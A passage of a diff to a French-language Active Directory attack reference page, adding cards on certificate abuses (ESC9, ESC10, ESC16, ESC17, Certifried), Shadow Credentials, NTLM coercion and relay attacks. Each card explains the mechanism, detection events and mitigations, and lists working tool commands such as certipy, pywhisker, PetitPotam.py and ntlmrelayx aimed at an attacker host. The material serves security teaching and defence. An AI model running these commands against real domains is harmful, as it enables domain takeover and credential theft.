+      <div class="ad-point"><code>certipy relay -target rpc://ca.domaine.lab</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc9" aria-labelledby="ad-t-esc9" data-panneau="esc9">
       <h2>ESC9</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un modèle sans extension de sécurité (pas de SID dans le certificat) et un DC en correspondance faible : le KDC reconnaît alors le certificat par l&rsquo;UPN qu&rsquo;il porte. Or l&rsquo;UPN se modifie par LDAP sur un compte qu&rsquo;on contrôle déjà.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc9.html" title="ESC9 — sans SID, le KDC se fie à l&#39;UPN" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc9.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Sans SID dans le certificat, le KDC doit bien s&rsquo;appuyer sur quelque chose : il prend l&rsquo;UPN. Et l&rsquo;UPN d&rsquo;un compte qu&rsquo;on contrôle se réécrit en une requête LDAP.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : droit d&rsquo;écriture sur un compte (souvent un compte machine), un modèle avec <code>CT_FLAG_NO_SECURITY_EXTENSION</code>, et <code>StrongCertificateBindingEnforcement</code> à 0 ou 1.</div>
+      <div class="ad-point"><strong>Butin</strong> : le TGT de l&rsquo;administrateur.</div>
+      <div class="ad-point">Après l&rsquo;authentification, l&rsquo;UPN est remis : l&rsquo;annuaire ne garde aucune trace de l&rsquo;échange.</div>
+      <div class="ad-point">Depuis la mise à jour de février 2025 (KB5014754, niveau 2), le KDC refuse ces correspondances : la faille ne vit plus que sur les domaines non patchés.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur <code>userPrincipalName</code> — un changement suivi d&rsquo;un retour est très suspect.</div>
+      <div class="ad-point">Journal système des DC, source Kdc : événement <strong>39</strong> (correspondance sans certificat fort).</div>
+      <div class="ad-point"><strong>Parade</strong> : niveau 2 de <code>StrongCertificateBindingEnforcement</code>, retirer le drapeau des modèles.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy account update -u utilisateur -p mdp -user pc01 -upn administrateur</code></div>
+      <div class="ad-point"><code>certipy req</code> puis <code>certipy auth -pfx</code> comme en ESC1</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc10" aria-labelledby="ad-t-esc10" data-panneau="esc10">
       <h2>ESC10</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Même scenario qu&rsquo;ESC9, mais la faiblesse est dans les réglages du contrôleur de domaine, pas dans le modèle. Un DC qui accepte la correspondance par UPN — en Kerberos ou en Schannel — se fie au nom plutôt qu&rsquo;au SID.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc10.html" title="ESC10 — la correspondance faible côté DC" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc10.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Deux réglages distincts, deux variantes : la correspondance Kerberos (<code>StrongCertificateBindingEnforcement</code> à 0, ou 1 en mode compatibilité) et la correspondance Schannel (<code>CertificateMappingMethods</code> avec le bit UPN <code>0x40000</code>).</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un droit d&rsquo;écriture sur un compte, et un DC avec l&rsquo;un des deux réglages faibles.</div>
+      <div class="ad-point"><strong>Butin</strong> : le TGT de l&rsquo;administrateur (variante Kerberos) ; une session LDAPS, IIS ou WinRM (variante Schannel).</div>
+      <div class="ad-point">La variante Schannel ignore totalement l&rsquo;extension de sécurité : même un certificat <strong>avec</strong> SID passe par l&rsquo;UPN.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Inventorier <code>StrongCertificateBindingEnforcement</code> et <code>CertificateMappingMethods</code> sur tous les DC.</div>
+      <div class="ad-point">Événements Kdc <strong>39</strong> / <strong>40</strong> en mode compatibilité.</div>
+      <div class="ad-point"><strong>Parade</strong> : niveau 2 partout, retirer le bit UPN de <code>CertificateMappingMethods</code>.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy find -stdout</code> affiche les deux réglages</div>
+      <div class="ad-point"><code>PassTheCert</code> / Schannel pour la variante LDAPS</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc16" aria-labelledby="ad-t-esc16" data-panneau="esc16">
       <h2>ESC16</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">L&rsquo;extension de sécurité est désactivée au niveau de la CA : tous les certificats qu&rsquo;elle émet sortent sans SID, quel que soit le modèle. Combiné à une correspondance faible, même chemin qu&rsquo;ESC9 — mais cette fois aucun modèle n&rsquo;y échappe.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc16.html" title="ESC16 — la CA omet le SID pour tout le monde" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc16.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le réglage est global à la CA : aucun modèle ne peut ajouter le SID à la place. Toutes les émissions de la CA deviennent des candidats ESC9.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : la CA avec l&rsquo;extension de sécurité désactivée, un droit d&rsquo;écriture sur un compte, et un DC en correspondance faible (<code>StrongCertificateBindingEnforcement</code> 0 ou 1).</div>
+      <div class="ad-point"><strong>Butin</strong> : le TGT de l&rsquo;administrateur.</div>
+      <div class="ad-point">ESC9 omet le SID <strong>par modèle</strong> ; ESC16 l&rsquo;omet <strong>pour toute la CA</strong> : c&rsquo;est toute la différence.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><code>certipy find</code> signale l&rsquo;absence d&rsquo;extension de sécurité sur la CA ; <code>certutil -getreg policy\EditFlags</code> côté CA.</div>
+      <div class="ad-point">Événement Kdc <strong>39</strong> sur les DC.</div>
+      <div class="ad-point"><strong>Parade</strong> : réactiver l&rsquo;extension de sécurité sur la CA, niveau 2 sur les DC.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy req</code> puis <code>certipy auth -pfx</code> — identique à ESC9</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-certifried" aria-labelledby="ad-t-certifried" data-panneau="certifried">
       <h2>Certifried</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un compte machine peut modifier son propre <code>dNSHostName</code>. On le remplace par le nom d&rsquo;un contrôleur de domaine, on demande un certificat du modèle « Machine » : le SAN sort de l&rsquo;attribut, et le certificat authentifie… le DC.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/certifried.html" title="Certifried — devenir le DC avec un certificat" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/certifried.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le SAN d&rsquo;un certificat Machine est copié de <code>dNSHostName</code>, et rien n&rsquo;empêche deux comptes d&rsquo;avoir le même nom d&rsquo;hôte. La CA vérifie l&rsquo;attribut — pas son unicité.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : créer ou contrôler un compte machine (<code>MachineAccountQuota</code>), et un modèle Machine avec SAN depuis <code>dNSHostName</code>.</div>
+      <div class="ad-point"><strong>Butin</strong> : un certificat qui authentifie un contrôleur de domaine — Domain Admin via PKINIT.</div>
+      <div class="ad-point">Corrigé depuis <strong>mai 2022</strong> (KB5014754 et correctif CVE-2022-26923) : l&rsquo;intérêt est pédagogique, et pour les parcs non patchés.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur <code>dNSHostName</code> d&rsquo;un compte machine.</div>
+      <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> sur la CA pour le modèle Machine depuis un compte inattendu.</div>
+      <div class="ad-point"><strong>Parade</strong> : patcher DC et CA, <code>MachineAccountQuota</code> à 0, surveiller l&rsquo;attribut.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy account update -u utilisateur -p mdp -user pc01 -dns dc01.domaine.lab</code></div>
+      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template Machine</code> puis <code>certipy auth -pfx</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-shadow-credentials" aria-labelledby="ad-t-shadow-credentials" data-panneau="shadow-credentials">
       <h2>Shadow Credentials</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">On écrit dans <code>msDS-KeyCredentialLink</code> d&rsquo;un compte notre propre clé publique. Le KDC accepte alors d&rsquo;authentifier ce compte par PKINIT avec notre clé privée : son TGT, sans jamais toucher à son mot de passe.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/shadow-credentials.html" title="Shadow Credentials — ajouter une clé à un compte" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/shadow-credentials.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">C&rsquo;est le mécanisme normal de « Windows Hello Entreprise » : l&rsquo;attribut liste les clés autorisées à se connecter au compte, et il se modifie par LDAP.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>GenericWrite</code>, <code>GenericAll</code> ou <code>WriteProperty</code> sur <code>msDS-KeyCredentialLink</code> ; DC 2016 ou plus.</div>
+      <div class="ad-point"><strong>Butin</strong> : le TGT du compte, souvent son hash NTLM — et la persistance : la clé reste tant qu&rsquo;on ne l&rsquo;a pas retirée.</div>
+      <div class="ad-point">Le mot de passe ne change pas : l&rsquo;utilisateur ne voit <strong>rien</strong>. C&rsquo;est la discrétion qui fait la force de l&rsquo;attaque.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur <code>msDS-KeyCredentialLink</code>.</div>
+      <div class="ad-point"><strong>4768</strong> avec <code>Pre-AuthType</code> 15 (PKINIT) pour un compte sans carte à puce ni Hello.</div>
+      <div class="ad-point"><strong>Parade</strong> : auditer l&rsquo;attribut, retirer les clés inconnues, restreindre les droits d&rsquo;écriture.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>pywhisker -d domaine.lab -u utilisateur -p motdepasse --target cible --add --device-id …</code></div>
+      <div class="ad-point"><code>certipy shadow auto -username utilisateur -password mdp -account cible</code></div>
+      <div class="ad-point"><code>Whisker.exe add /target:cible</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-esc17" aria-labelledby="ad-t-esc17" data-panneau="esc17">
       <h2>ESC17</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">ESC17 n&rsquo;attaque pas Kerberos mais les <strong>clients</strong> : avec un certificat serveur obtenu à tort pour le FQDN d&rsquo;un service légitime — WSUS, GLPI — on se fait passer pour ce service, et les agents installent ce qu&rsquo;on leur sert. Exécution de code en SYSTEM, sans toucher au DC.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/esc17.html" title="ESC17 — le faux serveur de mise à jour" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/esc17.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Un modèle qui laisse l&rsquo;inscrit fournir le sujet et autorise l&rsquo;EKU Server Authentication donne un certificat parfaitement valide pour un serveur légitime. Les clients, eux, font confiance au nom — pas à la topologie.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un modèle avec SAN libre et EKU Server Auth (très proche d&rsquo;ESC1, mais visant l&rsquo;EKU serveur) ; position MitM ; le FQDN réel du WSUS (lisible dans le registre ou la GPO).</div>
+      <div class="ad-point"><strong>Butin</strong> : exécution de code en <code>SYSTEM</code> sur les clients WSUS — la « mise à jour » signée par une CA du domaine est acceptée.</div>
+      <div class="ad-point">Même principe contre d&rsquo;autres agents TLS : <strong>GLPI</strong> (tâches de déploiement → RCE, outil <code>GLPwnIou</code>), et tout client qui fait confiance au certificat serveur sans épingle (pinning).</div>
+      <div class="ad-point">Rendue publique en 2025-2026 (Hack.lu / Troopers, outil <code>wsuks</code>).</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4886</strong> / <strong>4887</strong> pour un FQDN de serveur jamais vu dans les demandes.</div>
+      <div class="ad-point">Agents qui contactent une nouvelle adresse IP ; processus cmd / PowerShell enfants d&rsquo;un agent.</div>
+      <div class="ad-point"><strong>Parade</strong> : retirer le SAN libre des modèles serveur, épingle (pinning) des certificats sur WSUS (possible depuis 2021), segmentation.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>wsuks</code> — chaîne complète WSUS (demande de certificat, faux serveur, update)</div>
+      <div class="ad-point"><code>GLPwnIou</code> — variante GLPI</div>
+      <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ServeurWeb -upn wsus.domaine.lab</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-petitpotam" aria-labelledby="ad-t-petitpotam" data-panneau="petitpotam">
       <h2>PetitPotam</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un appel EFSRPC — avant le correctif, sans même s&rsquo;identifier — fait ouvrir à la cible un chemin UNC de notre choix. Pour l&rsquo;ouvrir, elle s&rsquo;authentifie chez nous : son NTLM part dans notre filet.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/petitpotam.html" title="PetitPotam — forcer une authentification NTLM" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/petitpotam.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La fonction EFSRPC ouvre le chemin au nom du service, pas de l&rsquo;appelant : l&rsquo;authentification part avec le compte machine de la cible.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : avant le correctif de CVE-2021-36942 (août 2021), aucun compte ; après, n&rsquo;importe quel compte authentifié.</div>
+      <div class="ad-point"><strong>Butin</strong> : une négociation NTLM de la cible — à casser, ou mieux, à relayer.</div>
+      <div class="ad-point">C&rsquo;est un <strong>prérequis</strong> d&rsquo;attaque, pas une escalade : la suite se joue dans les fiches relais.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5145</strong> sur <code>\hôte\IPC$</code> et les canaux <code>efsrpc</code> / <code>lsarpc</code>, suivis d&rsquo;une authentification sortante vers un hôte inconnu.</div>
+      <div class="ad-point"><strong>Parade</strong> : correctif CVE-2021-36942, désactiver EFSRPC si inutile, signature SMB et LDAP.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>python3 PetitPotam.py -d domaine.lab -u utilisateur -p motdepasse hote-attaquant dc01.domaine.lab</code></div>
+      <div class="ad-point"><code>coercer</code> regroupe toutes les variantes de coercition.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-printerbug" aria-labelledby="ad-t-printerbug" data-panneau="printerbug">
       <h2>PrinterBug</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le service Spooler d&rsquo;un serveur accepte qu&rsquo;on lui demande de prévenir un hôte à chaque changement de file d&rsquo;impression. Pour prévenir, il s&rsquo;authentifie chez cet hôte — avec le compte machine, même depuis un contrôleur de domaine.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/printerbug.html" title="PrinterBug — le spooler s&#39;authentifie pour vous" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/printerbug.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">L&rsquo;appel <code>RpcRemoteFindFirstPrinterChangeNotification</code> (MS-RPRN) est ouvert à tout utilisateur authentifié, et la notification part avec le compte machine.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : n&rsquo;importe quel compte du domaine, spooler actif sur la cible.</div>
+      <div class="ad-point"><strong>Butin</strong> : l&rsquo;authentification NTLM du contrôleur de domaine — de quoi enchaîner relais LDAP puis DCSync.</div>
+      <div class="ad-point">Le spooler est <strong>actif par défaut</strong> sur les contrôleurs de domaine : c&rsquo;est ce qui rend la coercition si fiable.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5145</strong> sur <code>spoolss</code>, puis <strong>4776</strong> pour le compte machine du DC depuis un hôte inconnu.</div>
+      <div class="ad-point"><strong>Parade</strong> : arrêter et désactiver le Spooler sur les contrôleurs de domaine — il y est rarement utile.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>python3 printerbug.py domaine.lab/utilisateur:motdepasse dc01.domaine.lab hote-attaquant</code></div>
+      <div class="ad-point"><code>SpoolSample.exe</code> côté Windows.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dfscoerce-shadowcoerce" aria-labelledby="ad-t-dfscoerce-shadowcoerce" data-panneau="dfscoerce-shadowcoerce">
       <h2>DFSCoerce &amp; ShadowCoerce</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Deux autres façons d&rsquo;obtenir le même résultat qu&rsquo;un PrinterBug : un appel MS-DFSNM (espaces de noms DFS) ou FSSRPC (clichés instantanés) dont un paramètre est un chemin UNC contrôlé par l&rsquo;attaquant.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/dfscoerce-shadowcoerce.html" title="DFSCoerce &amp; ShadowCoerce — deux canaux, un résultat" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/dfscoerce-shadowcoerce.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Même schéma que PetitPotam : le service ouvre le chemin avec le compte machine.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un compte authentifié ; le service DFS ou l&rsquo;agent VSS de fichiers présent sur la cible.</div>
+      <div class="ad-point"><strong>Butin</strong> : l&rsquo;authentification NTLM de la cible — à casser ou à relayer.</div>
+      <div class="ad-point">La boîte à outils <code>coercer</code> teste tous ces canaux automatiquement : PetitPotam, PrinterBug, DFS, Shadow, et d&rsquo;autres.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5145</strong>, puis authentification sortante anormale.</div>
+      <div class="ad-point"><strong>Parade</strong> : services inutiles arrêtés, signature SMB et LDAP.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>dfscoerce.py</code>, <code>ShadowCoerce.py</code></div>
+      <div class="ad-point"><code>coercer</code> — tous les canaux en un outil</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-privexchange" aria-labelledby="ad-t-privexchange" data-panneau="privexchange">
       <h2>PrivExchange</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Exchange permet à un utilisateur de s&rsquo;abonner à des notifications « push » vers une URL de son choix. Le serveur Exchange va frapper cette URL et s&rsquo;y authentifier, régulièrement, avec son compte machine — Tier 0.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/privexchange.html" title="PrivExchange — Exchange s&#39;authentifie pour nous" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/privexchange.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le serveur fait la requête à la place de l&rsquo;utilisateur, avec son propre compte — qui possède les droits de réplication du domaine.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : une boîte aux lettres. Exchange doit être présent.</div>
+      <div class="ad-point"><strong>Butin</strong> : l&rsquo;authentification NTLM du serveur Exchange — et par relais LDAP, le DCSync.</div>
+      <div class="ad-point">Correctif de 2019 : l&rsquo;URL de rappel est désormais validée. Les parcs patchés en sont à l&rsquo;abri — mais l&rsquo;architecture (Exchange Tier 0) reste.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4776</strong> pour le compte machine d&rsquo;Exchange depuis un hôte inhabituel ; abonnements EWS push inattendus.</div>
+      <div class="ad-point"><strong>Parade</strong> : patch, signature LDAP, retirer les droits de réplication aux serveurs Exchange.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>privexchange.py -h exchange.domaine.lab -d domaine.lab -u utilisateur -ah hôte-attaquant</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py -t ldap://dc.domaine.lab --escalate-user utilisateur</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-relais-ldap-rbcd" aria-labelledby="ad-t-relais-ldap-rbcd" data-panneau="relais-ldap-rbcd">
       <h2>Relais NTLM vers LDAP</h2>
@@ -683,219 +1046,1110 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-webdav-webclient" aria-labelledby="ad-t-webdav-webclient" data-panneau="webdav-webclient">
       <h2>WebDAV &amp; WebClient</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Plutôt que de faire s&rsquo;authentifier la victime en SMB — souvent signé — on lui fait ouvrir un chemin HTTP : son service WebClient parle WebDAV avec notre serveur. Même relais, mais en HTTP, avec des signatures rarement exigées.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/webdav-webclient.html" title="WebDAV — le relais qui contourne les signatures" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/webdav-webclient.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le service WebClient (bureaux Windows avec expérience utilisateur) est démarré à la demande et négocie NTLM sur HTTP : les signatures exigées côté SMB ne s&rsquo;appliquent pas.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : une coercition (PetitPotam, PrinterBug), WebClient présent et démarré sur la victime.</div>
+      <div class="ad-point"><strong>Butin</strong> : une authentification NTLM, à relayer vers LDAP ou une CA.</div>
+      <div class="ad-point"><strong>Limite</strong> : WebClient n&rsquo;existe pas sur Server Core, et il est souvent désactivé sur les serveurs — c&rsquo;est surtout une arme de poste.</div>
+      <div class="ad-point">Le combo classique depuis l&rsquo;extérieur : WebClient + relais LDAP, sans jamais toucher au SMB signé.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Service <code>WebClient</code> démarré sur un serveur ; requêtes <code>OPTIONS</code> / <code>PROPFIND</code> sortantes vers des hôtes inconnus.</div>
+      <div class="ad-point"><strong>Parade</strong> : désactiver WebClient partout où il ne sert pas.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntlmrelayx.py</code> sert le WebDAV et relaie</div>
+      <div class="ad-point"><code>PetitPotam.py -pipe</code> — variante via named pipe</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-cve-2025-33073" aria-labelledby="ad-t-cve-2025-33073" data-panneau="cve-2025-33073">
       <h2>CVE-2025-33073</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Une réflexion NTLM qui bat la signature SMB. La négociation est trompée par un identifiant de cible ajouté au SPN : une session signée est acceptée alors qu&rsquo;elle est relayée vers le SMB de la machine elle-même. SYSTEM, sans même un relais vers un autre hôte.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/cve-2025-33073.html" title="CVE-2025-33073 — la réflexion malgré la signature" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/cve-2025-33073.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La signature SMB arrête le relais vers un autre hôte — pas la réflexion. L&rsquo;astuce (identifiant de cible ajouté au SPN, dite « CMTI ») confond la liaison de la session : le client croit parler à un autre serveur, le serveur croit servir le client.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : position d&rsquo;homme du milieu ou de relais local, coercition possible. Corrigé en <strong>juin 2025</strong>.</div>
+      <div class="ad-point"><strong>Butin</strong> : une session SYSTEM sur la machine coercée — même avec la signature SMB imposée.</div>
+      <div class="ad-point">La même astuce a été étendue à la signature LDAP (octobre 2025, SpecterOps) : la famille ne s&rsquo;arrête pas là.</div>
+      <div class="ad-point"><strong>Parade</strong> : patcher juin 2025, privilégier Kerberos, bloquer NTLM — la signature seule ne suffit pas.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4624</strong> de type 3 pour le compte machine vers son propre SMB, hors usage légitime.</div>
+      <div class="ad-point">Authentifications NTLM vers des hôtes inconnus (la coercition amont reste visible).</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntlmrelayx</code> adapté à la réflexion — PoC publics de juin 2025, à citer vérifiés</div>
+      <div class="ad-point">Sources : Praetorian (« one-hop problem »), Synacktiv, Depth Security</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-drop-the-mic" aria-labelledby="ad-t-drop-the-mic" data-panneau="drop-the-mic">
       <h2>Drop the MIC</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le message AUTHENTICATE de NTLM porte un code d&rsquo;intégrité (MIC). En le retirant et en rétrogradant les drapeaux de la négociation, on relaye une session vers un serveur qui croit traiter un client sans MIC. Corrigé depuis 2019 : une fiche pour comprendre.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/drop-the-mic.html" title="Drop the MIC — relayer malgré la signature" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/drop-the-mic.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les serveurs non corrigés acceptaient une session sans MIC (CVE-2019-1040), puis une rétrogradation silencieuse des drapeaux (CVE-2019-1166).</div>
+      <div class="ad-point"><strong>Prérequis</strong> : position de relais, serveurs d&rsquo;époque non corrigés.</div>
+      <div class="ad-point"><strong>Butin</strong> : une session relayée vers LDAP, même avec signature exigée.</div>
+      <div class="ad-point"><strong>Corrigé depuis 2019</strong> : garder la fiche pour comprendre pourquoi les MIC et les drapeaux existent — et pourquoi les relais modernes jouent sur d&rsquo;autres angles (WebDAV, CVE-2025-33073).</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Sessions NTLM sans MIC dans les journaux.</div>
+      <div class="ad-point"><strong>Parade</strong> : mises à jour de juin 2019, signature LDAP.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntlmrelayx.py --remove-mic</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-relais-exchange" aria-labelledby="ad-t-relais-exchange" data-panneau="relais-exchange">
       <h2>Relais NTLM vers Exchange</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Exchange accepte NTLM sur ses services web (EWS, autodiscover, PowerShell). Une authentification relayée donne un accès à la boîte de la victime — ou à la console d&rsquo;administration si l&rsquo;on relaie un admin.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/relais-exchange.html" title="Relais NTLM vers Exchange — la boîte de la victime" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/relais-exchange.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Même mécanique de relais que ESC8, vers un service HTTP sans protection étendue.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : une victime coercable, EWS / autodiscover / PowerShell accessible en NTLM sans EPA.</div>
+      <div class="ad-point"><strong>Butin</strong> : la boîte de la victime ; avec un admin Exchange, la console d&rsquo;administration — donc Tier 0.</div>
+      <div class="ad-point">Même liste de parades qu&rsquo;ESC8, appliquée à Exchange : TLS + EPA partout.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntlmrelayx.py -t https://exchange.domaine.lab/EWS/Exchange.asmx --no-smb-server</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-empoisonnement-llmnr" aria-labelledby="ad-t-empoisonnement-llmnr" data-panneau="empoisonnement-llmnr">
